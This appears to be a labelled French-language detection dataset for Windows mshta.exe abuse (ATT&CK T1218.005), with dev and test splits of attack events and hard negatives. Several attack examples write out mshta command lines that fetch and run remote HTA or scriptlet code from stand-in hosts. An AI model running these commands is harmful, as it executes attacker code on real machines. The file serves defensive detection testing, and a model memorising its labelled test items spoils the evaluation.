@@ -1,0 +1,183 @@
+# Scénario annoté. source: otrf ou sigmahq = vrai événement ; synthetic = exemple écrit pour le projet.
+id: t1218_005_mshta
+technique: T1218.005
+name: Exécution de script par mshta
+description: Un attaquant utilise mshta.exe, un outil normal de Windows, pour exécuter du code VBScript ou JavaScript écrit dans la commande, ou un fichier HTA venant d'Internet ou d'un dossier de l'utilisateur.
+examples:
+- id: t1218_005_mshta-dev-a1
+  split: dev
+  kind: attack
+  source: otrf
+  note: 'Vraie attaque : VBScript qui lance PowerShell.'
+  file: defense_evasion/host/cmd_mshta_vbscript_execute_psh.zip
+  match: vbscript:Execute
+- id: t1218_005_mshta-dev-a2
+  split: dev
+  kind: attack
+  source: synthetic
+  note: HTA distant lancé par Word.
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: mshta.exe http://203.0.113.10/facture.hta
+    ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+    User: CORP\a.martin
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-dev-a3
+  split: dev
+  kind: attack
+  source: synthetic
+  note: JavaScript écrit dans la commande.
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: mshta javascript:var s=new ActiveXObject('WScript.Shell');s.Run('calc.exe');close();
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\a.martin
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-dev-a4
+  split: dev
+  kind: attack
+  source: synthetic
+  note: HTA téléchargé puis ouvert par la victime.
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: '"C:\Windows\System32\mshta.exe" "C:\Users\a.martin\Downloads\facture.hta"'
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\a.martin
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-dev-n1
+  split: dev
+  kind: hard_negative
+  source: synthetic
+  note: Aide d'un logiciel installé.
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: '"C:\Windows\System32\mshta.exe" "C:\Program Files\Contoso\Support\aide.hta"'
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\a.martin
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-dev-n2
+  split: dev
+  kind: hard_negative
+  source: synthetic
+  note: Configuration d'une imprimante.
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: mshta.exe "C:\Program Files (x86)\Imprimante\config.hta"
+    ParentImage: C:\Program Files (x86)\Imprimante\setup.exe
+    User: CORP\adm_dupont
+    IntegrityLevel: High
+- id: t1218_005_mshta-dev-n3
+  split: dev
+  kind: hard_negative
+  source: synthetic
+  note: 'Lancé sans argument : aucun script.'
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: mshta.exe
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\a.martin
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-dev-n4
+  split: dev
+  kind: hard_negative
+  source: synthetic
+  note: Un HTA lu dans le Bloc-notes n'est pas exécuté.
+  event:
+    Image: C:\Windows\System32\notepad.exe
+    OriginalFileName: NOTEPAD.EXE
+    CommandLine: notepad.exe C:\Scripts\facture.hta
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\adm_dupont
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-test-a1
+  split: test
+  kind: attack
+  source: otrf
+  note: 'Vraie attaque : JavaScript qui charge un script distant.'
+  file: defense_evasion/host/cmd_mshta_javascript_getobject_sct.zip
+  match: javascript:a=(GetObject
+- id: t1218_005_mshta-test-a2
+  split: test
+  kind: attack
+  source: otrf
+  note: 'Vraie attaque : HTA placé dans le dossier de démarrage.'
+  file: defense_evasion/host/psh_mshta_html_application_execution.zip
+  match: T1218.005.hta
+- id: t1218_005_mshta-test-a3
+  split: test
+  kind: attack
+  source: synthetic
+  note: HTA distant en HTTPS, en majuscules.
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: MSHTA HTTPS://example.net/promo.hta
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\a.martin
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-test-a4
+  split: test
+  kind: attack
+  source: synthetic
+  note: VBScript qui charge un script distant.
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: mshta vbscript:Close(Execute("GetObject(""script:http://198.51.100.7/a.sct"")"))
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\a.martin
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-test-n1
+  split: test
+  kind: hard_negative
+  source: synthetic
+  note: Écran d'accueil d'un logiciel installé.
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: mshta.exe "C:\Program Files\Fabrikam\Inventaire\accueil.hta"
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\a.martin
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-test-n2
+  split: test
+  kind: hard_negative
+  source: synthetic
+  note: Assistant d'installation sur un partage interne.
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: mshta.exe \\srv-apps.corp.local\deploiement\installer.hta
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\adm_dupont
+    IntegrityLevel: High
+- id: t1218_005_mshta-test-n3
+  split: test
+  kind: hard_negative
+  source: synthetic
+  note: Recherche du mot mshta dans des scripts.
+  event:
+    Image: C:\Windows\System32\findstr.exe
+    OriginalFileName: FINDSTR.EXE
+    CommandLine: findstr /s /i "mshta" C:\Scripts\*.cmd
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_dupont
+    IntegrityLevel: High
+- id: t1218_005_mshta-test-n4
+  split: test
+  kind: hard_negative
+  source: synthetic
+  note: Lecture d'une page de documentation.
+  event:
+    Image: C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe
+    OriginalFileName: msedge.exe
+    CommandLine: '"C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" https://intranet.corp.local/doc/mshta.html'
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\a.martin
+    IntegrityLevel: Medium
